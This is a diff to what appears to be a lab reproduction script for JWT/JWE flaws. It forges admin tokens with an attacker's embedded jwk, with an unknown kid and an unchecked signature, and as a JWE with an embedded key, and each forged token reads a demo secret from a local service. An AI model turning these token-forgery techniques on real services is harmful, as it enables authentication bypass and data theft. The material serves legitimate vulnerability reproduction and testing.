@@ -9,8 +9,13 @@ BASE_URL="http://127.0.0.1:${PORT}"
 export LAB_PORT PORT
 
 for cmd in curl python3; do
-  command -v "$cmd" >/dev/null 2>&1 || { echo "ERROR: required command not found: ${cmd}" >&2; exit 1; }
+  command -v "$cmd" >/dev/null 2>&1 || { echo "ERROR: required command not found: ${cmd}" >&2; exit 2; }
 done
+# 偽造トークンはホストの python3 の cryptography で組み立てる（コンテナの中の物は使わない）
+if ! python3 -c 'import cryptography' >/dev/null 2>&1; then
+  echo "ERROR: the host python3 has no 'cryptography' package. Install it first (e.g. 'python3 -m pip install cryptography')." >&2
+  exit 2
+fi
 
 echo "=== [0] Waiting for service readiness (${BASE_URL}/ready) ==="
 ready_ok=0
@@ -58,15 +63,15 @@ if st != 200 or not al.secret_leaked(b):
 print(f"REPRODUCED Layer 1: forged token (no kid, attacker's jwk in header) read the demo secret (HTTP {st})")
 
 print("=== [2] Layer 2: app treats an unknown kid as 'key rotating' and skips signature verification ===")
-# 未知の kid、jwk も付けない（ライブラリの層1とは無関係）。アプリが無検証で中身を信じるか
-tok = al.forge_jws(role="admin", kid="rogue-kid", embed_jwk=False)
+# 未知の kid（実行のたびに乱数）、jwk も付けない（ライブラリの層1とは無関係）。アプリが無検証で中身を信じるか
+tok = al.forge_jws(role="admin", embed_jwk=False)
 st, b = al.call("GET", "/api/admin/demo-secret", tok)
 if st != 200 or not al.secret_leaked(b):
     fail(f"expected forged unknown-kid token (no jwk) to be accepted, got {st} {b}")
 print(f"REPRODUCED Layer 2: forged token (unknown kid, no jwk, bad signature) read the demo secret (HTTP {st})")
 
 print("=== [3] Layer 3: the JWE (encrypted) path has the same token-embedded-key fallback ===")
-tok = al.forge_jwe(role="admin", kid="rogue-kid", embed_jwk=True)
+tok = al.forge_jwe(role="admin", embed_jwk=True)
 st, b = al.call("GET", "/api/admin/demo-secret", tok)
 if st != 200 or not al.secret_leaked(b):
     fail(f"expected forged JWE with embedded key to be accepted, got {st} {b}")
